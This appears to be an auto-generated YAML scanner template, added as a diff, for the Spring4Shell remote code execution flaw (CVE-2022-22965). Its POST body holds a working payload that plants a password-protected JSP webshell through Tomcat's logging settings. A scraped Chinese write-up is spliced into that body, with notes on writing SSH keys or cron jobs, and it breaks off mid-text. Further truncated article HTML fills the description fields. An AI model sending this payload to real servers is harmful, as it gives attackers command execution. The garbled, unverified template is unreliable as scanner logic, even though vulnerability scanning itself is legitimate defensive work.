@@ -1,0 +1,153 @@
+Id:
+VulnIde: 'vuln-Tss-19209'
+Name: 'ATT&amp;CK-Spring Framework(CVE-2022-22965)远程代码执行漏洞'
+CVEId: 'CVE-2022-22965'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/handling_form_submission_complete_war/greeting'
+    Headers: |-
+      User-Agent: python-requests/2.27.1
+      Accept: */*
+      suffix: %>//
+      c1: Runtime
+      c2: <%
+      DNT: 1
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bsuffix%7Di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=C:\JAVA\Tomcat\apache-tomcat-8.5.72\webapps\handling_form_submission_complete_war&class.module.classLoader.resources.context.parent.pipeline.first.prefix=tomcatwar&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833368708371.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E注意：这里webapps/ROOT是写入相对路径，C:\JAVA\Tomcat\apache-tomcat-8.5.72\webapps\handling_form_submission_complete_war是写入相对路径；同时，路径只能写入1次，无法修改，所以验证漏洞存在，写入webshell时，需要知道网站的相对路径，或者绝对路径，才可以写入成功。因此，对于linux环境，漏洞利用，可以写入ssh密钥，或者定时任务，比写入webshell更有价值；%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833368457303.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E写入内容对比发现，直接写入webshell，%等特殊字符会造成乱码；%3C/p%3E
+      %3Cp%3E输入：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E%3c%25%20%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%3e%0a%0a
+      %3C/pre%3E
+      %3Cp%3Eurl解码：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<% if("j".equals(request.getParameter("pwd"))){ java.io.InputStream in = %{c1}i.getRuntime().exec(request.getParameter("cmd")).getInputStream(); int a = -1; byte[] b = new byte[2048]; while((a=in.read(b))!=-1){ out.println(new String(b)); } } >
+      %3C/pre%3E
+      %3Cp%3E解决办法，通过头信息，将特殊字符写入进去。%3C/p%3E
+      %3Cp%3E输入：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bsuffix%7Di
+      %3C/pre%3E
+      %3Cp%3Eurl解码：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E%{c2}i if("j".equals(request.getParameter("pwd"))){ java.io.InputStream in = %{c1}i.getRuntime().exec(request.getParameter("cmd")).getInputStream(); int a = -1; byte[] b = new byte[2048]; while((a=in.read(b))!=-1){ out.println(new String(b)); } } %{suffix}i
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833369432883.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E写入内容对比：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833370299938.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+      %3Cp%3E漏洞分析%3C/p%3E
+      %3Cp%3E首先，在 spring-beans-5.3.15-sources.jar下， %3C/p%3E
+      %3Cp%3E\org\springframework\beans\BeanWrapperImpl.java 设置断点调试；post参数：username=admin&password=admin。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eprotected BeanPropertyHandler getLocalPropertyHandler(String propertyName) {
+      PropertyDescriptor pd = getCachedIntrospectionResults().getPropertyDescriptor(propertyName);
+      return (pd != null ? new BeanPropertyHandler(pd) : null);
+      }
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833370561130.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E跟进getPropertyDescriptor方法，发现key值具有class属性，而JDK9及以上版本可以通过class.module.classLoader获取classLoader；%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833371449281.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E设置post内容：%3C/p%3E
+      %3Cp%3Eclass.m
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ATT&amp;CK-Spring Framework(CVE-2022-22965)远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EATT&CK-Spring Framework(CVE-2022-22965)远程代码执行漏洞%3C/h1%3E
+  %3Cp%3E原创 小海 雷神众测 2022-06-07 15:00%3C/p%3E
+  %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3ESTATEMENT%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E声明%3C/strong%3E%3C/p%3E
+  %3Cp%3E由于传播、利用此文所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，雷神众测及文章作者不为此承担任何责任。%3C/p%3E
+  %3Cp%3E雷神众测拥有对此文章的修改和解释权。如欲转载或传播此文章，必须保证此文章的完整性，包括版权声明等全部内容。未经雷神众测允许，不得任意修改或者增减此文章内容，不得以任何方式将其用于商业目的。%3C/p%3E
+  %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+  %3Cp%3E前言%3C/p%3E
+  %3Cp%3E**原理：**springmvc中通过方法形参来接收页面请求的key/value数据，经过参数绑定，将key/value数据绑定到controller方法的形参上。然后，参数绑定过程中，key值存在能够调用class属性，而JDK9及以上版本可以通过class.module.classLoader获取classLoader，利用该特性，完成配置参数的修改；%3C/p%3E
+  %3Cp%3E**触发该漏洞需要满足三个基本条件：**Tomcat容器；使用JDK9及以上版本的Spring MVC框架；Spring 框架以及衍生的框架spring-beans-*.jar 文件；%3C/p%3E
+  %3Cp%3E**漏洞影响版本：**版本低于5.3.18和5.2.20的Spring框架或其衍生框架构建的网站或应用。%3C/p%3E
+  %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E环境搭建%3C/strong%3E%3C/p%3E
+  %3Cp%3E先下载源码 Spring4Shell-POC ，注意：tomcat环境下运行；%3C/p%3E
+  %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-49598）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149598
+  https://github.com/gelusus/wxvl
+  https://github.com/spring-projects/spring-framework/commit/002546b3e4b8d791ea6acccb81eb3168f51abb15
+  https://github.com/spring-projects/spring-framework/commit/002546b3e4b8d791ea6acccb81eb3168f51abb15%3C/a%3E
+  https://mp.weixin.qq.com/s/kgw-O4Hsd9r2vfme3Y2Ynwhttps://www.freebuf.com/vuls/327457.htmlhttps://github.com/reznok/Spring4Shell-POC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ATT&amp;CK-Spring Framework(CVE-2022-22965)远程代码执行漏洞
+    Description: |
+      【语料描述】ATT&amp;CK-Spring Framework(CVE-2022-22965)远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EATT&CK-Spring Framework(CVE-2022-22965)远程代码执行漏洞%3C/h1%3E
+      %3Cp%3E原创 小海 雷神众测 2022-06-07 15:00%3C/p%3E
+      %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3ESTATEMENT%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E声明%3C/strong%3E%3C/p%3E
+      %3Cp%3E由于传播、利用此文所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，雷神众测及文章作者不为此承担任何责任。%3C/p%3E
+      %3Cp%3E雷神众测拥有对此文章的修改和解释权。如欲转载或传播此文章，必须保证此文章的完整性，包括版权声明等全部内容。未经雷神众测允许，不得任意修改或者增减此文章内容，不得以任何方式将其用于商业目的。%3C/p%3E
+      %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+      %3Cp%3E前言%3C/p%3E
+      %3Cp%3E**原理：**springmvc中通过方法形参来接收页面请求的key/value数据，经过参数绑定，将key/value数据绑定到controller方法的形参上。然后，参数绑定过程中，key值存在能够调用class属性，而JDK9及以上版本可以通过class.module.classLoader获取classLoader，利用该特性，完成配置参数的修改；%3C/p%3E
+      %3Cp%3E**触发该漏洞需要满足三个基本条件：**Tomcat容器；使用JDK9及以上版本的Spring MVC框架；Spring 框架以及衍生的框架spring-beans-*.jar 文件；%3C/p%3E
+      %3Cp%3E**漏洞影响版本：**版本低于5.3.18和5.2.20的Spring框架或其衍生框架构建的网站或应用。%3C/p%3E
+      %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E环境搭建%3C/strong%3E%3C/p%3E
+      %3Cp%3E先下载源码 Spring4Shell-POC ，注意：tomcat环境下运行；%3C/p%3E
+      %3Cp%3E%3Cimg src="/file/file/2025/20250428/silovlex.svg" alt="image"%3E%3C/p%
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-49598）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-49598)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-49598). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
